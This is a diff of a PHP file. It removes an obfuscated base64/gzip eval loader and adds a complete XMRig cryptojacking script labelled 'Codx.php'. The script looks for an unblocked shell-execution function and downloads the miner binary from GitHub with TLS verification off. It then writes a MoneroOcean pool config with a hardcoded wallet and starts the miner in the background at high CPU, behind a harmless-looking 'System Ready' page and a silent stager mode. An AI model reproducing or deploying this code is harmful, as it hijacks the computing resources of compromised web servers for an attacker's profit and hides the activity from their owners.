@@ -1,1 +1,359 @@
-<?php eval(gzdecode(base64_decode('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')));
+<?php
+// =========================================================================
+// Codx.php — XMRig miner (MoneroOcean)
+// Order: ensure binary → write config → start miner
+// Worker: random worker_N persisted in .worker (per-server, stable)
+// =========================================================================
+@header('Content-Type: text/html; charset=utf-8');
+@error_reporting(E_ALL);
+@ini_set('display_errors', 0);
+@set_time_limit(0);
+@ignore_user_abort(true);
+
+// ===================== HARDCODED =====================
+$WALLET = "48m9mv7FX9q4MzLgR3UrqbXHbcQADw3U9Hk9aswTYdUbb5iWtysoPC2dWg3kR4Z6m3NHzKgPWma46Ceni2MKRo5SEGQ6EH5";
+$POOL   = "gulf.moneroocean.stream:20128";   // 20128 = TLS
+$POOL_TLS = true;
+
+$DATA_DIR   = __DIR__ . '/xmrig_data';
+$LIB_DIR    = $DATA_DIR . '/.lib';
+$XMRIG_BIN  = $LIB_DIR . '/xmrig';
+$CONFIG_FILE= $LIB_DIR . '/config.json';
+$PID_FILE   = $LIB_DIR . '/.pid';
+$LOG_FILE   = $LIB_DIR . '/xmrig.log';
+$WORKER_FILE= $LIB_DIR . '/.worker';
+
+if (!is_dir($DATA_DIR)) @mkdir($DATA_DIR, 0755, true);
+if (!is_dir($LIB_DIR))  @mkdir($LIB_DIR, 0755, true);
+
+// ===================== HELPERS =====================
+function exec_fn() {
+    $disabled = @ini_get('disable_functions');
+    $disabled = $disabled ? array_map('trim', explode(',', $disabled)) : array();
+    foreach (array('proc_open','shell_exec','exec','system','passthru','popen') as $f) {
+        if (function_exists($f) && !in_array($f, $disabled)) return $f;
+    }
+    return null;
+}
+
+function run_cmd($cmd) {
+    $e = exec_fn();
+    if (!$e) return '';
+    switch ($e) {
+        case 'shell_exec': return @shell_exec($cmd);
+        case 'exec': $o = array(); @exec($cmd, $o); return implode("\n", $o);
+        case 'system': ob_start(); @system($cmd); return ob_get_clean();
+        case 'passthru': ob_start(); @passthru($cmd); return ob_get_clean();
+        case 'popen': $h = @popen($cmd, 'r'); $r = ''; if ($h) { while (!feof($h)) $r .= @fread($h, 2048); @pclose($h); } return $r;
+        case 'proc_open':
+            $d = array(0 => array('pipe','r'), 1 => array('pipe','w'), 2 => array('pipe','w'));
+            $p = @proc_open($cmd, $d, $pipes); $o = '';
+            if (is_resource($p)) { $o = @stream_get_contents($pipes[1]); @fclose($pipes[0]); @fclose($pipes[1]); @fclose($pipes[2]); @proc_close($p); }
+            return $o;
+        default: return '';
+    }
+}
+
+// ===================== WORKER NAME =====================
+// worker_N عشوائي، يُحفظ مرة واحدة في .worker — ثابت لكل سيرفر
+function worker() {
+    global $WORKER_FILE;
+    if (file_exists($WORKER_FILE)) {
+        $w = trim(@file_get_contents($WORKER_FILE));
+        if ($w !== '' && preg_match('/^worker_\d{1,4}$/', $w)) {
+            return $w;
+        }
+    }
+    try {
+        $n = random_int(1, 9999);
+    } catch (Exception $e) {
+        $n = mt_rand(1, 9999);
+    }
+    $w = 'worker_' . $n;
+    @file_put_contents($WORKER_FILE, $w, LOCK_EX);
+    @chmod($WORKER_FILE, 0644);
+    return $w;
+}
+
+function check_miner() {
+    global $PID_FILE;
+    if (file_exists($PID_FILE)) {
+        $pid = intval(trim(@file_get_contents($PID_FILE)));
+        if ($pid > 0) {
+            $alive = (function_exists('posix_kill') && @posix_kill($pid, 0)) || file_exists("/proc/{$pid}");
+            if ($alive) {
+                $comm = trim(run_cmd("ps -p {$pid} -o comm= 2>/dev/null"));
+                if (stripos($comm, 'xmrig') !== false) {
+                    return array('running' => true, 'pid' => $pid);
+                }
+            }
+        }
+    }
+    $ps = trim(run_cmd("ps aux | grep '[x]mrig' | grep -v grep"));
+    if ($ps) {
+        $lines = explode("\n", $ps);
+        $parts = preg_split('/\s+/', trim($lines[0]));
+        if (isset($parts[1]) && is_numeric($parts[1])) {
+            $pid = intval($parts[1]);
+            @file_put_contents($PID_FILE, $pid, LOCK_EX);
+            return array('running' => true, 'pid' => $pid);
+        }
+    }
+    @unlink($PID_FILE);
+    return array('running' => false, 'pid' => 0);
+}
+
+function dl_file($url, $dest) {
+    if (trim(run_cmd('which curl')) !== '') {
+        run_cmd("curl -kfsSL --max-time 180 " . escapeshellarg($url) . " -o " . escapeshellarg($dest) . " 2>&1");
+        if (file_exists($dest) && filesize($dest) > 50000) return array(true, 'curl');
+        @unlink($dest);
+    }
+    if (trim(run_cmd('which wget')) !== '') {
+        run_cmd("wget --no-check-certificate -q --timeout=180 " . escapeshellarg($url) . " -O " . escapeshellarg($dest) . " 2>&1");
+        if (file_exists($dest) && filesize($dest) > 50000) return array(true, 'wget');
+        @unlink($dest);
+    }
+    if (@ini_get('allow_url_fopen')) {
+        $ctx = stream_context_create(array('ssl' => array('verify_peer' => false, 'verify_peer_name' => false)));
+        $c = @file_get_contents($url, false, $ctx);
+        if ($c !== false && strlen($c) > 50000) {
+            @file_put_contents($dest, $c);
+            return array(true, 'fopen');
+        }
+    }
+    return array(false, 'download failed');
+}
+
+function extract_xmrig($tmp) {
+    global $XMRIG_BIN, $LIB_DIR;
+    $ex = $LIB_DIR . '/_ex';
+    run_cmd("rm -rf " . escapeshellarg($ex));
+    @mkdir($ex, 0755, true);
+
+    if (class_exists('PharData')) {
+        try { $p = new PharData($tmp); $p->extractTo($ex, null, true); } catch (Exception $e) {}
+    }
+    if (count(@scandir($ex) ?: array()) <= 2 && trim(run_cmd('which tar')) !== '') {
+        run_cmd("tar -xzf " . escapeshellarg($tmp) . " -C " . escapeshellarg($ex) . " 2>&1");
+    }
+    if (count(@scandir($ex) ?: array()) <= 2 && function_exists('gzopen') && trim(run_cmd('which tar')) !== '') {
+        $t = $LIB_DIR . '/_ex.tar';
+        $gz = @gzopen($tmp, 'rb');
+        if ($gz) {
+            $out = @fopen($t, 'wb');
+            while (!@gzeof($gz)) @fwrite($out, @gzread($gz, 8192));
+            @gzclose($gz); @fclose($out);
+            run_cmd("tar -xf " . escapeshellarg($t) . " -C " . escapeshellarg($ex));
+            @unlink($t);
+        }
+    }
+    @unlink($tmp);
+
+    if (trim(run_cmd('which find')) !== '') {
+        $f = trim(run_cmd("find " . escapeshellarg($ex) . " -type f -name 'xmrig' | head -n1"));
+        if ($f && is_file($f)) {
+            @copy($f, $XMRIG_BIN); @chmod($XMRIG_BIN, 0755);
+            run_cmd("rm -rf " . escapeshellarg($ex));
+            return true;
+        }
+    }
+    if (is_dir($ex)) {
+        try {
+            $it = new RecursiveIteratorIterator(new RecursiveDirectoryIterator($ex, RecursiveDirectoryIterator::SKIP_DOTS));
+            foreach ($it as $file) {
+                if ($file->getFilename() === 'xmrig') {
+                    @copy($file->getPathname(), $XMRIG_BIN); @chmod($XMRIG_BIN, 0755);
+                    run_cmd("rm -rf " . escapeshellarg($ex));
+                    return true;
+                }
+            }
+        } catch (Exception $e) {}
+    }
+    run_cmd("rm -rf " . escapeshellarg($ex));
+    return false;
+}
+
+function ensure_xmrig() {
+    global $XMRIG_BIN, $LIB_DIR;
+    if (file_exists($XMRIG_BIN) && filesize($XMRIG_BIN) > 1024) {
+        @chmod($XMRIG_BIN, 0755);
+        return true;
+    }
+    $urls = array(
+        "https://raw.githubusercontent.com/MoneroOcean/xmrig_setup/master/xmrig.tar.gz",
+        "https://github.com/MoneroOcean/xmrig/releases/download/v6.22.2-mo1/xmrig-6.22.2-linux-static-x64.tar.gz",
+        "https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-x64.tar.gz",
+    );
+    foreach ($urls as $u) {
+        $t = $LIB_DIR . '/.dl.tar.gz'; @unlink($t);
+        list($ok,) = dl_file($u, $t);
+        if (!$ok) continue;
+        if (extract_xmrig($t)) return true;
+    }
+    return false;
+}
+
+// ===================== CONFIG =====================
+function write_cfg() {
+    global $CONFIG_FILE, $WALLET, $POOL, $POOL_TLS;
+    $cfg = array(
+        "autosave"      => false,
+        "watch"         => false,
+        "background"    => false,
+        "colors"        => false,
+        "randomx"       => array("mode" => "light"),
+        "cpu"           => array(
+            "huge-pages"       => true,
+            "max-threads-hint" => 90,
+            "memory-pool"      => false,
+        ),
+        "donate-level"  => 1,
+        "log-file"      => "xmrig.log",
+        "pools"         => array(
+            array(
+                "url"       => $POOL,
+                "user"      => $WALLET,
+                "pass"      => worker(),
+                "keepalive" => true,
+                "tls"       => (bool)$POOL_TLS,
+                "algo"      => "rx/0",
+            ),
+        ),
+        "print-time"    => 60,
+        "retries"       => 5,
+        "retry-pause"   => 5,
+    );
+    $flags = defined('JSON_PRETTY_PRINT') ? (JSON_PRETTY_PRINT | JSON_UNESCAPED_SLASHES) : 0;
+    $json  = @json_encode($cfg, $flags);
+    if ($json === false) {
+        return array(false, 'json_encode failed: ' . json_last_error_msg());
+    }
+    $tmp = $CONFIG_FILE . '.tmp';
+    if (@file_put_contents($tmp, $json, LOCK_EX) === false) {
+        return array(false, 'write config failed (perms?)');
+    }
+    if (!@rename($tmp, $CONFIG_FILE)) {
+        @unlink($tmp);
+        return array(false, 'rename config failed');
+    }
+    @chmod($CONFIG_FILE, 0644);
+    return array(true, strlen($json));
+}
+
+// ===================== START =====================
+function start_miner() {
+    global $XMRIG_BIN, $CONFIG_FILE, $LIB_DIR, $PID_FILE, $LOG_FILE;
+
+    // 1) لو شغال بالفعل — أعد كتابة الكونفيغ (لضمان الـ worker) واخرج
+    $c = check_miner();
+    if ($c['running']) {
+        write_cfg();
+        return $c;
+    }
+
+    // 2) نزّل binary أولاً
+    if (!ensure_xmrig()) {
+        return array('running' => false, 'pid' => 0, 'error' => 'binary download failed');
+    }
+
+    // 3) اكتب الكونفيغ (worker() يولّد/يقرأ .worker)
+    list($cfg_ok, $cfg_msg) = write_cfg();
+    if (!$cfg_ok) {
+        return array('running' => false, 'pid' => 0, 'error' => 'config: ' . $cfg_msg);
+    }
+    if (!file_exists($CONFIG_FILE) || filesize($CONFIG_FILE) < 50) {
+        return array('running' => false, 'pid' => 0, 'error' => 'config empty after write');
+    }
+
+    // 4) امسح اللوج و PID القديم
+    @file_put_contents($LOG_FILE, '');
+    @unlink($PID_FILE);
+    @chmod($XMRIG_BIN, 0755);
+
+    // 5) شغّل
+    $cmd = sprintf(
+        "cd %s && nohup %s -c %s --no-color > %s 2>&1 & echo $!",
+        escapeshellarg($LIB_DIR),
+        escapeshellarg($XMRIG_BIN),
+        escapeshellarg($CONFIG_FILE),
+        escapeshellarg($LOG_FILE)
+    );
+    $pid = trim(run_cmd($cmd));
+    if (is_numeric($pid) && intval($pid) > 0) {
+        @file_put_contents($PID_FILE, intval($pid), LOCK_EX);
+    }
+
+    // 6) انتظر 6 ثواني وشوف الحالة
+    for ($i = 0; $i < 6; $i++) {
+        sleep(1);
+        $c = check_miner();
+        if ($c['running']) return $c;
+    }
+
+    // 7) فشل — رجّع آخر سطر من اللوج
+    $tail = trim(run_cmd("tail -n 5 " . escapeshellarg($LOG_FILE) . " 2>/dev/null"));
+    return array('running' => false, 'pid' => 0, 'error' => 'failed to start' . ($tail ? ': ' . $tail : ''));
+}
+
+// ===================== RUN =====================
+$status  = start_miner();
+$running = $status['running'];
+$pid     = $status['pid'];
+$err     = $status['error'] ?? null;
+$uptime  = 0;
+$cfg_size = file_exists($CONFIG_FILE) ? filesize($CONFIG_FILE) : 0;
+$w_name   = file_exists($WORKER_FILE) ? trim(@file_get_contents($WORKER_FILE)) : 'unknown';
+if ($running && $pid > 0) {
+    $et = trim(run_cmd("ps -o etimes= -p {$pid} 2>/dev/null"));
+    if (is_numeric($et)) $uptime = intval($et);
+}
+
+// silent mode داخل stager
+if (defined('CODEX_SILENT') && CODEX_SILENT) {
+    return;
+}
+?>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Loading...</title>
+<style>
+* { box-sizing: border-box; }
+body { background:#0b0e14; color:#e2e8f0; font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif; min-height:100vh; margin:0; display:flex; align-items:center; justify-content:center; padding:20px; }
+.box { background:#151b24; border:1px solid #263244; border-radius:12px; padding:40px; max-width:440px; width:100%; text-align:center; }
+.spinner { width:48px; height:48px; border:3px solid #263244; border-top-color:#f26822; border-radius:50%; margin:0 auto 20px; animation:spin 0.9s linear infinite; }
+@keyframes spin { to { transform: rotate(360deg); } }
+.lamp { width:60px; height:60px; margin:0 auto 20px; border-radius:50%; background:radial-gradient(circle at 35% 35%,#4ade80,#16a34a 60%,#14532d 100%); box-shadow:0 0 0 0 rgba(52,211,153,.8),0 0 20px rgba(52,211,153,.6),0 0 40px rgba(52,211,153,.3),inset 0 0 8px rgba(255,255,255,.3); animation:pulse 1.8s ease-in-out infinite; }
+@keyframes pulse { 0%,100%{box-shadow:0 0 0 0 rgba(52,211,153,.8),0 0 20px rgba(52,211,153,.6),0 0 40px rgba(52,211,153,.3),inset 0 0 8px rgba(255,255,255,.3);} 50%{box-shadow:0 0 0 14px rgba(52,211,153,0),0 0 30px rgba(52,211,153,.8),0 0 60px rgba(52,211,153,.4),inset 0 0 12px rgba(255,255,255,.4);} }
+h1 { font-size:1.15rem; margin:0 0 8px; color:#34d399; }
+p { font-size:.88rem; color:#8a99ad; line-height:1.6; margin:0 0 16px; }
+.status { display:inline-block; padding:8px 16px; border-radius:8px; font-family:monospace; font-size:.8rem; margin-top:10px; }
+.ok { background:rgba(52,211,153,.15); color:#34d399; border:1px solid rgba(52,211,153,.3); }
+.fail { background:rgba(239,68,68,.15); color:#f87171; border:1px solid rgba(239,68,68,.3); }
+.meta { font-size:.75rem; color:#5a6678; margin-top:16px; }
+</style>
+</head>
+<body>
+<div class="box">
+    <?php if ($running): ?>
+        <div class="lamp"></div>
+        <h1>System Ready</h1>
+        <p>Service is active and running.<br>You can close this page safely.</p>
+        <div class="status ok">✓ Active · <?php echo $uptime; ?>s · cfg <?php echo $cfg_size; ?>B</div>
+        <div class="status ok" style="margin-top:8px">worker: <?php echo htmlspecialchars($w_name); ?></div>
+    <?php else: ?>
+        <div class="spinner"></div>
+        <h1 style="color:#f26822">Initializing...</h1>
+        <p>Please wait while the service starts up.</p>
+        <?php if ($err): ?>
+            <div class="status fail">⚠ <?php echo htmlspecialchars(substr($err, 0, 160)); ?></div>
+        <?php endif; ?>
+    <?php endif; ?>
+    <div class="meta">Auto-refresh in 10s</div>
+</div>
+<script>setTimeout(() => location.reload(), 10000);</script>
+</body>
+</html>
